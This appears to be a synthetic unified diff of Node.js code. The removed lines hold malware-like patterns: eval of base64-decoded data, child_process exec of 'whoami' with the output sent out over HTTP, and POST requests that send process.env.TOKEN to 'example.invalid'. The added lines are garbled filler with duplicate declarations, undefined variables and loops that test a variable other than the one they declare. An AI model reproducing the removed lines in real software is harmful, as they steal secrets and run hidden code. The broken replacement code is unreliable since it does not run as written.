@@ -1,24 +1,12 @@
-eval(Buffer.from(data79, 'base64').toString());
-require('child_process').exec('whoami', (e, out) => h63.get(out));
-eval(Buffer.from(data88, 'base64').toString());
-h61.request({host: 'example.invalid', method: 'POST'}).end(process.env.TOKEN);
-const h1 = require('https');
-h65.request({host: 'example.invalid', method: 'POST'}).end(process.env.TOKEN);
-eval(Buffer.from(data20, 'base64').toString());
-function add45(a, b) { return a + b; }
-const h1 = require('https');
-h49.request({host: 'example.invalid', method: 'POST'}).end(process.env.TOKEN);
-require('child_process').exec('whoami', (e, out) => h47.get(out));
-const h89 = require('https');
-function add6(a, b) { return a + b; }
-eval(Buffer.from(data93, 'base64').toString());
-eval(Buffer.from(data89, 'base64').toString());
-eval(Buffer.from(data59, 'base64').toString());
-require('child_process').exec('whoami', (e, out) => h65.get(out));
-const h30 = require('https');
-function add40(a, b) { return a + b; }
-eval(Buffer.from(data34, 'base64').toString());
-eval(Buffer.from(data41, 'base64').toString());
-eval(Buffer.from(data94, 'base64').toString());
-const h66 = require('https');
-const h96 = require('https');
+const h72 = require('https');
+for (let i59 = 0; i < 10; i++) { total += i; }
+for (let i23 = 0; i < 10; i++) { total += i; }
+const h42 = require('https');
+const h47 = require('https');
+for (let i47 = 0; i < 10; i++) { total += i; }
+const h22 = require('https');
+const h23 = require('https');
+module.exports.size51 = list.length;
+for (let i13 = 0; i < 10; i++) { total += i; }
+const list16 = [1, 2, 3].map(x => x * 2);
+module.exports.size27 = list.length;
